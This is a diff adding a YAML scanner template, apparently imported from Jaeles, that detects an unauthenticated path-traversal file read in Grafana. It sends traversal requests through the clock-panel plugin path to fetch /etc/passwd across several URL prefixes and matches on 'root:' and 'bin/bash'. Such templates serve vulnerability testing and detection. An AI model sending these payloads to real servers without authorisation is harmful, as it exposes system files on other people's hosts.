@@ -1,0 +1,67 @@
+id: jaeles-grafana-unauth-lfi
+name: Grafana Unauth LFI
+severity: high
+tags:
+- common
+- lfi
+- jaeles
+info:
+  imported-from: jaeles
+  limitations: Jaeles also asks ports 3000; scan those as targets of their own.
+requests:
+- method: GET
+  path:
+  - '{{endpoint}}public/plugins/grafana-clock-panel/../../../../../../etc/passwd'
+  headers:
+    User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:55.0) Gecko/20100101 Firefox/55
+    Content-Type: application/json
+    Referer: '{{BaseURL}}/login'
+  attack: batteringram
+  payloads:
+    endpoint:
+    - /
+    - /grafana/
+    - /debug/grafana/
+    - /-/grafana/
+    - /gitlab/-/grafana/
+    - /-/debug/grafana/
+  redirects: false
+  matchers-condition: and
+  matchers:
+  - type: status
+    status:
+    - 200
+  - type: word
+    words:
+    - 'root:'
+  - type: word
+    words:
+    - bin/bash
+- method: GET
+  path:
+  - '{{endpoint}}public/plugins/grafana-clock-panel/../|..%2f../|..%2f../|..%2f../|..%2f../|..%2f../|..%2f/etc/passwd'
+  headers:
+    User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:55.0) Gecko/20100101 Firefox/55
+    Content-Type: application/json
+    Referer: '{{BaseURL}}/login'
+  attack: batteringram
+  payloads:
+    endpoint:
+    - /
+    - /grafana/
+    - /debug/grafana/
+    - /-/grafana/
+    - /gitlab/-/grafana/
+    - /-/debug/grafana/
+  redirects: false
+  matchers-condition: and
+  matchers:
+  - type: status
+    status:
+    - 200
+  - type: word
+    words:
+    - 'root:'
+  - type: word
+    words:
+    - bin/bash
